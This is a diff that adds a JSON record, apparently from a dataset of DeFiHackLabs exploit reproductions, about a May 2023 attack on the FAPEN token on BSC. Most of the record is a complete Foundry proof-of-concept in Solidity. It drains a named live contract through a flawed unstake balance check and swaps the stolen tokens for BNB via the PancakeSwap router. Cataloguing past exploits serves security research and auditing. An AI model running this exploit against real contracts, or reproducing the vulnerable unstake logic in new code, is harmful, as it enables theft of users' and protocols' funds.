@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20230529_fapen",
+  "slug": "fapen_wrongbalanceche",
+  "vuln_type": "Wrong balance check",
+  "protocol_name": "FAPEN",
+  "attack_date": "2023-05-29",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "FAPEN - Wrong balance check - Lost: ~$600 - Lost: ~$600",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~600 USD$\n// Vulnerable contract address: https://bscscan.com/address/0xf3f1abae8bfeca054b330c379794a7bf84988228\n\n// @Info\n// Vulnerable contract code: https://bscscan.com/address/0xf3f1abae8bfeca054b330c379794a7bf84988228#code\n// Vulnerability: Wrong balance check in unstake function\n\n// @Analysis - https://twitter.com/hexagate_/status/1663501550600302601\n\ninterface IFAPEN is IERC20 {\n    function unstake(\n        uint256 amount\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IFAPEN FAPEN = IFAPEN(0xf3F1aBae8BfeCA054B330C379794A7bf84988228);\n    IERC20 WBNB = IERC20(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 28_637_846);\n        cheats.label(address(FAPEN), \"FAPEN\");\n        cheats.label(address(WBNB), \"WBNB\");\n        cheats.label(address(Router), \"Router\");\n    }\n\n    function testUnstake() public {\n        deal(address(this), 0);\n        emit log_named_decimal_uint(\"Amount of BNB before attack\", address(this).balance, 18);\n        // Vulnerability lies in unstake function. Bad logic in balance check\n        FAPEN.unstake(FAPEN.balanceOf(address(FAPEN)));\n        FAPEN.approve(address(Router), type(uint256).max);\n        address[] memory path = new address[](2);\n        path[0] = address(FAPEN);\n        path[1] = address(WBNB);\n        Router.swapExactTokensForETHSupportingFeeOnTransferTokens(\n            FAPEN.balanceOf(address(this)), 0, path, address(this), block.timestamp\n        );\n        emit log_named_decimal_uint(\"Amount of BNB after attack\", address(this).balance, 18);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-05/FAPEN_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$600"
+  }
+}
